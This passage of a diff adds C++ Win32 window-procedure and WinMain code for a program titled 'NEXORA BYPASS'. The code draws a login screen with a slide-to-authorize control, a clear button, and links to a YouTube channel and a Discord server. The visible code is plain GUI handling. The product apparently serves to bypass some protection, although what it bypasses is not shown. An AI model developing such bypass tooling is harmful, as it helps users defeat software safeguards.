+                    CloseClipboard();
+                } else if (wParam == 'A') {
+                    g_inputChars.clear();
+                }
+            }
+            return 0;
+        }
+
+        case WM_MOUSEMOVE: {
+            int x = GET_X_LPARAM(lParam), y = GET_Y_LPARAM(lParam);
+            if (g_isDraggingSlider && g_stage == STAGE_LOGIN) {
+                float maxTravel = R_SLIDER_TRACK.w - HANDLE_W - (HANDLE_PAD * 2.0f);
+                g_sliderPos = ClampF(g_dragStartPos + (float)(x - g_dragStartX) / maxTravel, 0.0f, 1.0f);
+                RenderLayeredFrame();
+                return 0;
+            }
+            if (g_stage == STAGE_DOWNLOAD_COMPLETE) {
+                bool hc = R_CLOSE_BTN.Contains(x, y);
+                bool hcont = R_CONTINUE_LOGIN_BTN.Contains(x, y);
+                if (hc != g_hoverClose || hcont != g_hoverContinueLogin) {
+                    g_hoverClose = hc; g_hoverContinueLogin = hcont;
+                    RenderLayeredFrame();
+                }
+                SetCursor(LoadCursor(nullptr, (hc || hcont) ? IDC_HAND : IDC_ARROW));
+            } else if (g_stage == STAGE_LOGIN) {
+                bool hc = R_CLOSE_BTN.Contains(x, y);
+                bool hy = R_YOUTUBE_BTN.Contains(x, y);
+                bool hd = R_DISCORD_BTN.Contains(x, y);
+                bool hclr = !g_inputChars.empty() && R_CLEAR_BTN.Contains(x, y);
+                if (hc != g_hoverClose || hy != g_hoverYouTube || hd != g_hoverDiscord || hclr != g_hoverClear) {
+                    g_hoverClose = hc; g_hoverYouTube = hy; g_hoverDiscord = hd; g_hoverClear = hclr;
+                    RenderLayeredFrame();
+                }
+                bool hand = (hc || hy || hd || hclr || R_SLIDER_TRACK.Contains(x, y));
+                SetCursor(LoadCursor(nullptr, hand ? IDC_HAND : (R_INPUT_BOX.Contains(x, y) ? IDC_IBEAM : IDC_ARROW)));
+            } else {
+                bool hc = R_CLOSE_BTN.Contains(x, y);
+                if (hc != g_hoverClose) {
+                    g_hoverClose = hc;
+                    RenderLayeredFrame();
+                }
+                SetCursor(LoadCursor(nullptr, hc ? IDC_HAND : IDC_ARROW));
+            }
+            return 0;
+        }
+
+        case WM_LBUTTONDOWN: {
+            int x = GET_X_LPARAM(lParam), y = GET_Y_LPARAM(lParam);
+            if (R_CLOSE_BTN.Contains(x, y)) { PostQuitMessage(0); return 0; }
+
+            if (g_stage == STAGE_DOWNLOAD_COMPLETE) {
+                if (R_CONTINUE_LOGIN_BTN.Contains(x, y)) {
+                    g_stage = STAGE_LOGIN;
+                    g_stageTime = 0.0f;
+                    RenderLayeredFrame();
+                    return 0;
+                }
+            } else if (g_stage == STAGE_LOGIN) {
+                if (R_YOUTUBE_BTN.Contains(x, y)) {
+                    ShellExecuteW(nullptr, L"open", L"https://www.youtube.com/@Nexora_Corporation", nullptr, nullptr, SW_SHOWNORMAL);
+                    return 0;
+                }
+                if (R_DISCORD_BTN.Contains(x, y)) {
+                    ShellExecuteW(nullptr, L"open", L"https://discord.gg/Uh482EW8MR", nullptr, nullptr, SW_SHOWNORMAL);
+                    return 0;
+                }
+                if (!g_inputChars.empty() && R_CLEAR_BTN.Contains(x, y)) {
+                    g_inputChars.clear(); g_inputFocused = true;
+                    RenderLayeredFrame(); return 0;
+                }
+                if (R_INPUT_BOX.Contains(x, y)) {
+                    g_inputFocused = true; g_caretBlink = 0.0f;
+                    RenderLayeredFrame(); return 0;
+                }
+                g_inputFocused = false;
+                if (R_SLIDER_TRACK.Contains(x, y)) {
+                    g_isDraggingSlider = true; g_dragStartX = x; g_dragStartPos = g_sliderPos;
+                    SetCapture(hwnd); return 0;
+                }
+            }
+            ReleaseCapture();
+            SendMessageW(hwnd, WM_NCLBUTTONDOWN, HTCAPTION, 0);
+            return 0;
+        }
+
+        case WM_LBUTTONUP: {
+            if (g_isDraggingSlider) {
+                g_isDraggingSlider = false;
+                ReleaseCapture();
+                if (g_sliderPos >= 0.72f) BeginAuthorization();
+                RenderLayeredFrame();
+            }
+            return 0;
+        }
+
+        case WM_ERASEBKGND: return 1;
+
+        case WM_PAINT: {
+            PAINTSTRUCT ps;
+            BeginPaint(hwnd, &ps);
+            EndPaint(hwnd, &ps);
+            return 0;
+        }
+
+        case WM_DESTROY:
+            KillTimer(hwnd, TIMER_FRAME);
+            PostQuitMessage(0);
+            return 0;
+    }
+    return DefWindowProcW(hwnd, msg, wParam, lParam);
+}
+
+// ============================================================================
+// ENTRY POINT
+// ============================================================================
+int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE, LPSTR, int nCmdShow) {
+    SecurityGuard::Enforce();
+    SetProcessDPIAware();
+    InitializeCriticalSection(&g_cs);
+
+    GdiplusStartupInput gdiplusStartupInput;
+    GdiplusStartup(&g_gdiplusToken, &gdiplusStartupInput, nullptr);
+
+    WNDCLASSEXW wc{};
+    wc.cbSize = sizeof(WNDCLASSEXW);
+    wc.style = CS_HREDRAW | CS_VREDRAW;
+    wc.lpfnWndProc = WndProc;
+    wc.hInstance = hInstance;
+    wc.hCursor = LoadCursor(nullptr, IDC_ARROW);
+    wc.lpszClassName = L"NexoraBypassClass";
+    RegisterClassExW(&wc);
+
+    int sx = (GetSystemMetrics(SM_CXSCREEN) - WIN_W) / 2;
+    int sy = (GetSystemMetrics(SM_CYSCREEN) - WIN_H) / 2;
+
+    g_hWnd = CreateWindowExW(WS_EX_APPWINDOW | WS_EX_LAYERED, L"NexoraBypassClass", L"NEXORA BYPASS",
+                             WS_POPUP | WS_VISIBLE, sx, sy, WIN_W, WIN_H,
+                             nullptr, nullptr, hInstance, nullptr);
+
+    ShowWindow(g_hWnd, nCmdShow);
+    RenderLayeredFrame();
+
+    MSG msg;
+    while (GetMessageW(&msg, nullptr, 0, 0)) {
+        TranslateMessage(&msg);
+        DispatchMessageW(&msg);
+    }
+
+    GdiplusShutdown(g_gdiplusToken);
+    DeleteCriticalSection(&g_cs);
+    return (int)msg.wParam;
+}
